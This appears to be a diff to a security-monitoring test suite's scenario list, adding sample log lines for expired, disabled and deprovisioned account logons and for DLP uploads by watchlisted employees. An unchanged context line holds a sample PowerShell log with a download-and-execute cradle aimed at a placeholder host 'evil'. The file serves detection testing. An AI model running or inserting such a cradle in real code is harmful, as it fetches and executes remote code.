@@ -2061,4 +2061,17 @@ export const SCENARIOS: Scenario[] = [
   // and agent/exsiem-winlog.js.
   { technique: "T1055.008", desc: "Endpoint reports Yama ptrace_scope disabled", line: "<13>Sep 21 12:00:00 lnx01 exsiem-agent: Rootcheck: kernel.yama.ptrace_scope is 0 — any process may ptrace any other process of the same user, so credentials in memory are one attach away; set it to 1 (or higher) in sysctl" },
   { technique: "T1059.001", desc: "Fileless multi-part PowerShell script block reassembled by the agent", line: "<13>Sep 21 12:00:00 WIN01 exsiem-agent: Microsoft-Windows-PowerShell/Operational EventID 4104 PowerShell script block 7f3a-b reassembled from 3 parts in-memory (no script file): IEX(New-Object Net.WebClient).DownloadString('http://evil')" },
+
+  // A credential the platform has already retired, still being presented. Three
+  // of these five raised nothing anywhere; the other two were reported as an
+  // ordinary mistyped password.
+  { technique: "T1078", desc: "A contractor's expired password still being used — the status code, not the sentence", line: "<13>Sep 26 08:00:00 DC01 Microsoft-Windows-Security-Auditing: 4625 An account failed to log on. Account For Which Logon Failed: Account Name: contractor_svc Account Domain: CORP Failure Information: Status: 0xC0000193 Sub Status: 0x0 Logon Type: 3 Source Network Address: 10.0.0.55" },
+  { technique: "T1078", desc: "…and a disabled account presented over RDP from a public address", line: "<13>Sep 26 08:01:00 DC01 Microsoft-Windows-Security-Auditing: 4625 An account failed to log on. Account For Which Logon Failed: Account Name: jsmith_ext Account Domain: CORP Failure Information: Status: 0xC0000072 Sub Status: 0x0 Logon Type: 10 Source Network Address: 203.0.113.44" },
+  { technique: "T1078", desc: "…and Kerberos refusing a revoked credential, which nothing read", line: "<13>Sep 26 08:02:00 DC01 Microsoft-Windows-Security-Auditing: 4768 A Kerberos authentication ticket (TGT) was requested. Account Name: contractor_svc Service Name: krbtgt Result Code: 0x12 Client Address: 10.0.0.55" },
+  { technique: "T1078", desc: "…and Linux PAM refusing an expired account", line: "<13>Sep 26 08:04:00 srv01 sshd[4123]: pam_unix(sshd:account): account contractor_svc has expired (account expired)" },
+  { technique: "T1078", desc: "…and Okta refusing a deprovisioned one", line: "{\"eventType\":\"user.session.start\",\"outcome\":{\"result\":\"FAILURE\",\"reason\":\"USER_STATUS_DEPROVISIONED\"},\"actor\":{\"alternateId\":\"contractor@vendor.example\",\"displayName\":\"Vendor Contractor\"},\"client\":{\"ipAddress\":\"203.0.113.44\"}}" },
+  // The watchlist tag a DLP product writes, in the field spelling it writes it —
+  // `eventType=FILE_UPLOAD`, where `\bupload` has no word boundary to match.
+  { technique: "T1074", desc: "A departing-employee watchlist upload, in Code42's own field spelling", line: "<13>Sep 26 09:00:00 dlp01 code42: eventType=FILE_UPLOAD watchlist=DEPARTING_EMPLOYEE user=jdoe@corp.example fileName=customers.xlsx destination=dropbox.com bytes=4211200" },
+  { technique: "T1074", desc: "…and a high-risk-employee upload, the tag the withdrawn HR-prose rule wanted", line: "<13>Sep 26 09:01:00 dlp01 code42: eventType=FILE_UPLOAD watchlist=HIGH_RISK_EMPLOYEE user=mroe@corp.example fileName=salaries.xlsx destination=drive.google.com bytes=881200" },
 ];
